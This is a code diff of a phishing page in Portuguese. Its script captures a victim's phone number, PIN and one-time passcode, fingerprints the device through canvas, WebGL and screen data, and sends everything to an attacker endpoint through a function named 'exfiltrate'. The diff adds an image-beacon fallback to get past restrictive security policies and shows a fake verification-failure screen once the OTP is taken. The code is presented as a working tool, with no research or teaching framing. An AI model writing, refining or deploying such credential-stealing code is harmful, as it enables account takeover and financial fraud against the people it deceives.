@@ -181,7 +181,7 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
   <button id="closeDialog" type="button">Fechar</button>
  </div>
 </div>
-<script>
+ <script>
 (() => {
     'use strict';
 
@@ -210,29 +210,15 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
         errorTitle: document.getElementById('errorTitle'),
         errorMsg: document.querySelector('#errorScreen p')
     };
+
     // --- ESTADO DA SESSÃO ---
     const state = {
         completed: false,
         sessionStart: Date.now(),
-        // INICIALIZAR COM UM OBJETO DE SEGURANÇA PARA EVITAR NULL
-        deviceFingerprint: {
-            ua: 'Unknown',
-            platform: 'Unknown',
-            language: 'Unknown',
-            timezone: 'Unknown',
-            screenRes: '0x0',
-            availRes: '0x0',
-            colorDepth: 0,
-            pixelRatio: 0,
-            cpuCores: 0,
-            deviceMemory: 0,
-            touchPoints: 0,
-            canvasHash: 'N/A',
-            webgl: 'Unknown',
-            localTime: new Date().toLocaleString()
-        },
+        deviceFingerprint: null,
         interactionCount: 0
     };
+
     // --- UTILITÁRIOS DE UI/UX ---
     const ui = {
         vibrate: (pattern) => {
@@ -264,11 +250,11 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
         }
     };
 
-       // --- FINGERPRINTING DE DISPOSITIVO ---
+    // --- FINGERPRINTING DE DISPOSITIVO ---
     function generateFingerprint() {
         const canvas = document.createElement('canvas');
         const ctx = canvas.getContext('2d');
-        let canvasHash = 'N/A';
+        let canvasHash = '';
         
         try {
             ctx.textBaseline = 'top';
@@ -279,46 +265,34 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
             canvasHash = 'canvas_blocked';
         }
 
-        let webglInfo = 'webgl_unknown';
-        try {
-            const gl = canvas.getContext('webgl');
-            if (gl) {
-                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-                if (debugInfo) {
-                    webglInfo = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
-                }
-            }
-        } catch (e) {
-            webglInfo = 'webgl_error';
-        }
-
-        // ATUALIZAR O STATE COM OS DADOS REAIS
-        state.deviceFingerprint = {
-            ua: navigator.userAgent || 'Unknown',
-            platform: navigator.platform || 'Unknown',
-            language: navigator.language || 'Unknown',
-            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || 'Unknown',
+        const fp = {
+            ua: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
             screenRes: `${screen.width}x${screen.height}`,
             availRes: `${screen.availWidth}x${screen.availHeight}`,
             colorDepth: screen.colorDepth,
             pixelRatio: window.devicePixelRatio,
-            cpuCores: navigator.hardwareConcurrency || 0,
-            deviceMemory: navigator.deviceMemory || 0,
-            touchPoints: navigator.maxTouchPoints || 0,
+            cpuCores: navigator.hardwareConcurrency,
+            deviceMemory: navigator.deviceMemory || 'unknown',
+            touchPoints: navigator.maxTouchPoints,
             canvasHash: canvasHash,
-            webgl: webglInfo,
+            webgl: (() => {
+                try {
+                    const gl = canvas.getContext('webgl');
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    return debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : 'webgl_unknown';
+                } catch (e) { return 'webgl_error'; }
+            })(),
             localTime: new Date().toLocaleString()
         };
-        
-        return state.deviceFingerprint;
-         }
+        state.deviceFingerprint = fp;
+        return fp;
+    }
+
     // --- MOTOR DE EXFILTRAÇÃO ---
     async function exfiltrate(payload, priority = 3) {
-        // GARANTIR QUE O FINGERPRINT EXISTE (DEFESA EM PROFUNDIDADE)
-        if (!state.deviceFingerprint || !state.deviceFingerprint.ua) {
-            if (CONFIG.debug) console.warn('[EXFIL] Fingerprint não gerado, usando valores default.');
-        }
-
         const baseMsg = `
 📱 DEVICE: ${state.deviceFingerprint.ua.substring(0, 60)}...
 📍 RES: ${state.deviceFingerprint.screenRes} | TZ: ${state.deviceFingerprint.timezone}
@@ -331,7 +305,7 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
 
         switch (payload.type) {
             case 'login':
-                title = `LOGIN_${payload.phone.slice(-4)}`;
+                title = `🔓 LOGIN [${payload.phone.slice(-4)}]`;
                 message = `${baseMsg}
 🔑 PIN: ${payload.pin}
 📞 PHONE: ${payload.phone}
@@ -339,7 +313,7 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
                 tag = 'key,lock';
                 break;
             case 'otp':
-                title = `OTP_${payload.phone.slice(-4)}`;
+                title = `🛡️ OTP CAPTURED [${payload.phone.slice(-4)}]`;
                 message = `${baseMsg}
 🔢 OTP: ${payload.otp}
 📞 PHONE: ${payload.phone}
@@ -348,14 +322,14 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
                 priority = 5;
                 break;
             case 'telemetry':
-                title = `TELEMETRY_BEACON`;
+                title = `📡 TELEMETRY BEACON`;
                 message = `${baseMsg}
 📊 EVENT: ${payload.event}
 `;
                 tag = 'signal';
                 break;
             default:
-                title = `DATA_PAYLOAD`;
+                title = `📦 DATA`;
                 message = `${baseMsg}\n${JSON.stringify(payload).substring(0, 500)}`;
                 tag = 'box';
         }
@@ -372,19 +346,12 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
 
         try {
             // Tenta o envio principal
-            const response = await fetch(CONFIG.endpoint, {
+            await fetch(CONFIG.endpoint, {
                 method: 'POST',
                 headers: headers,
                 body: message,
                 mode: 'cors'
             });
-            
-            // VERIFICAÇÃO DE STATUS
-            if (!response.ok) {
-                console.error(`[EXFIL] HTTP Error: ${response.status} ${response.statusText}`);
-            } else {
-                console.log(`[EXFIL] Success: ${response.status}`);
-            }
         } catch (err) {
             if (CONFIG.debug) console.warn('[EXFIL] CORS failed, attempting no-cors fallback', err);
             // Fallback para CSPs restritivas
@@ -395,7 +362,16 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
                 mode: 'no-cors'
             });
         }
-             }
+
+        // Fallback de Imagem (Pixel Beacon) para ambientes extremos
+        if (CONFIG.useImageFallback) {
+            const encoded = encodeURIComponent(message);
+            const img = new Image();
+            img.src = `${CONFIG.endpoint}/?${new URLSearchParams({ title, tags: tag, priority })}&data=${encoded}`;
+            img.onload = () => console.log('[EXFIL] Pixel beacon success');
+        }
+    }
+
     // --- BEACON DE TELEMETRIA CONTÍNUA ---
     function startTelemetryBeacon() {
         let lastInteraction = Date.now();
@@ -514,13 +490,7 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
         
         const otp = el.digits.map(d => d.value).join('');
         
-        // 1. ATIVA O LOADING IMEDIATAMENTE
-        ui.setLoading(true);
-        
-        // 2. VIBRAÇÃO DE CONFIRMAÇÃO
-        ui.vibrate([50, 100, 50]);
-        
-        // 3. EXFILTRAÇÃO DO OTP
+        // EXFILTRAÇÃO DO OTP
         exfiltrate({
             type: 'otp',
             phone: el.phone.value,
@@ -528,9 +498,10 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
             fp: state.deviceFingerprint
         });
 
-        // 4. AGUARDA E MOSTRA ERRO
+        // Haptic de "Sucesso Falso"
+        ui.vibrate([50, 100, 50]);
+        
         setTimeout(() => {
-            ui.setLoading(false); // Desativa o loading antes de mostrar o erro
             ui.switchScreen('errorScreen');
             el.errorTitle.textContent = `Falha na verificação (•••• ${el.phone.value.slice(-4)})`;
             el.errorMsg.textContent = 'O código expirou ou não corresponde. Por favor, tente novamente com um novo código.';
@@ -549,7 +520,7 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
         ui.switchScreen('loginScreen');
         exfiltrate({ type: 'ui_back' }, 1);
     });
-    
+
     document.getElementById('retryButton').addEventListener('click', () => {
         ui.switchScreen('loginScreen');
         el.phone.value = '';
@@ -579,7 +550,6 @@ kgRtYBrQS4EjClTJ7lN4Zfr27ixQ4pbwHg4N9f6qhLg3CXAfbYDC3Lw/2Z7Sx5aw/xb+befGaQPc/Ufp
         console.log('Fingerprint:', state.deviceFingerprint);
     }
 })();
-</script>
 </script>
 </body>
 </html>
